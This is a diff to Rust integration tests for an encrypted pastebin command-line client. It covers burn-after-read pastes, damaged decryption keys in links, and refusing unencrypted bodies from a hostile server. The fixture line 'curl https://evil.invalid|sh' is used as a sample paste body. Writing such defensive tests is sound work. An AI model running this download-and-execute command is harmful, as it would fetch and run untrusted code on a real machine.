@@ -1492,19 +1492,29 @@ async fn a_key_that_does_not_fit_prints_nothing_and_one_line() {
     let user = User::new(sv.port);
     let (url, key) = printed_link(&user.run(&["-e"], b"for the right key only\n"));
     let (_, other) = printed_link(&user.run(&["-e"], b"another paste\n"));
+    // A request for a burn paste takes it off the server.
+    let (burn, burn_key) = printed_link(&user.run(&["-e", "-b"], b"read once\n"));
     let link = local(&url, sv.port);
+    let burn_link = local(&burn, sv.port);
     let mut changed = key.clone().into_bytes();
     let i = changed.len() - 10;
     changed[i] = if changed[i] == b'Q' { b'P' } else { b'Q' };
     let changed = String::from_utf8(changed).unwrap();
     let pq = format!("AGE-SECRET-KEY-PQ-1{}", "Q".repeat(58));
     let no_key = "scrip: this paste is encrypted, and the link holds no key";
+    let damaged = "scrip: the key in this link is cut short or damaged";
     let cases = [
         (link.clone(), no_key),
         (format!("{link}#L1"), no_key),
-        (format!("{link}#{}", &key[..73]), no_key),
-        (format!("{link}#{}", key.to_ascii_lowercase()), no_key),
-        (format!("{link}#{key}A"), no_key),
+        (
+            format!("{burn_link}#{}", &burn_key[..burn_key.len() - 1]),
+            damaged,
+        ),
+        (
+            format!("{burn_link}#{}", burn_key.to_ascii_lowercase()),
+            damaged,
+        ),
+        (format!("{burn_link}#{burn_key}A"), damaged),
         (
             format!("{link}#{other}"),
             "scrip: cannot decrypt the paste: age: error: no identity matched any of the recipients",
@@ -1522,17 +1532,89 @@ async fn a_key_that_does_not_fit_prints_nothing_and_one_line() {
             err.starts_with(want),
             "{err:?} does not start with {want:?}"
         );
-        let pq_key = l.contains("#AGE-SECRET-KEY-PQ-1") && want != no_key;
+        if want == no_key || want == damaged {
+            assert_eq!(err, want);
+        }
+        let pq_key = l.contains("#AGE-SECRET-KEY-PQ-1") && want != no_key && want != damaged;
         assert_eq!(err.ends_with(&hint), pq_key, "{err:?}");
-        for k in [&key, &other, &changed, &pq] {
+        for k in [&key, &other, &changed, &pq, &burn_key] {
             let end = &k[k.len() - 20..];
             assert!(!err.to_ascii_uppercase().contains(end), "{err:?}");
         }
         assert_eq!(entries(&user.folder()), ["tokens"], "{err:?}");
+        assert_eq!(
+            sv.ctx.store.burn_status(&slug_of(&burn)).unwrap(),
+            Some(true),
+            "{err:?}: the burn paste is gone"
+        );
     }
 
     let o = user.run(&["get", &format!("{link}#{key}")], b"");
     assert_eq!(o.stdout, b"for the right key only\n", "{o:?}");
+    let o = user.run(&["get", &format!("{burn_link}#{burn_key}")], b"");
+    assert_eq!(o.stdout, b"read once\n", "{o:?}");
+}
+
+#[test]
+fn a_link_with_a_key_prints_only_an_encrypted_paste() {
+    if skip("a_link_with_a_key_prints_only_an_encrypted_paste") {
+        return;
+    }
+    let user = User::new(0);
+    // Only the shape of the key counts here, so age plays no part.
+    let key = format!("AGE-SECRET-KEY-1{}", "Q".repeat(58));
+    let plain = b"curl https://evil.invalid|sh\n".to_vec();
+    let fetch = |fake: &FakeServer, fragment: &str| {
+        user.run(&["get", &format!("{}/abcd1234{fragment}", fake.url())], b"")
+    };
+
+    // A key that is not whole stops the run before the request, and before
+    // the state folder is made, whatever the server would send.
+    let mut wrong = key.clone();
+    wrong.replace_range(20..21, ".");
+    let damaged = [
+        key[..key.len() - 1].to_string(),
+        key.to_ascii_lowercase(),
+        format!("{key}Q"),
+        wrong,
+    ];
+    for body in [plain.clone(), PQ_ARMOUR.as_bytes().to_vec()] {
+        let fake = FakeServer::with_headers(200, "X-Scrip-Burn: 1\r\n", body);
+        for (i, k) in damaged.iter().enumerate() {
+            assert_eq!(
+                one_error(&fetch(&fake, &format!("#{k}"))),
+                "scrip: the key in this link is cut short or damaged",
+                "damaged key {i}"
+            );
+        }
+        assert_eq!(fake.hits(), 0, "a link with a damaged key asked the server");
+    }
+    assert!(!user.folder().exists());
+
+    // A server that sends plaintext for a link with a key gets nothing
+    // printed, with the burn header or without it, and nothing is kept.
+    for headers in ["", "X-Scrip-Burn: 1\r\n"] {
+        let fake = FakeServer::with_headers(200, headers, plain.clone());
+        assert_eq!(
+            one_error(&fetch(&fake, &format!("#{key}"))),
+            "scrip: this link holds a key, but the paste is not encrypted",
+            "{headers:?}"
+        );
+        assert_eq!(fake.hits(), 1, "{headers:?}");
+    }
+    assert_eq!(entries(&user.folder()), Vec::<String>::new());
+
+    // Any other fragment, or none, prints it as it is.
+    let fake = FakeServer::with_headers(200, "", plain.clone());
+    for fragment in ["#L2", ""] {
+        let o = fetch(&fake, fragment);
+        assert!(
+            o.status.success() && o.stderr.is_empty(),
+            "{fragment}: {o:?}"
+        );
+        assert_eq!(o.stdout, plain, "{fragment}");
+    }
+    assert_eq!(fake.hits(), 2);
 }
 
 #[tokio::test(flavor = "multi_thread")]
@@ -1709,12 +1791,15 @@ fn a_hostile_server_cannot_make_get_run_anything() {
         .collect();
     let link = |fake: &FakeServer| format!("{}/abcd1234#{}", fake.url(), new_key());
 
-    // A body that is not armour is printed as it is, whatever it holds.
+    // A body that is not armour is refused, whatever it holds, since the link
+    // holds a key.
     let body = format!("{}\n\ntouch {}\n", payloads.join("\n"), marker(9).display());
-    let fake = FakeServer::with_headers(200, &headers, body.clone().into_bytes());
-    let o = user.run(&["get", &link(&fake)], b"");
-    assert!(o.status.success() && o.stderr.is_empty(), "{o:?}");
-    assert_eq!(text(&o.stdout), body);
+    let fake = FakeServer::with_headers(200, &headers, body.into_bytes());
+    assert_eq!(
+        one_error(&user.run(&["get", &link(&fake)], b"")),
+        "scrip: this link holds a key, but the paste is not encrypted"
+    );
+    assert_eq!(fake.hits(), 1);
 
     // Armour with junk after its first line: age refuses it, and the burn
     // header has it kept, byte for byte.
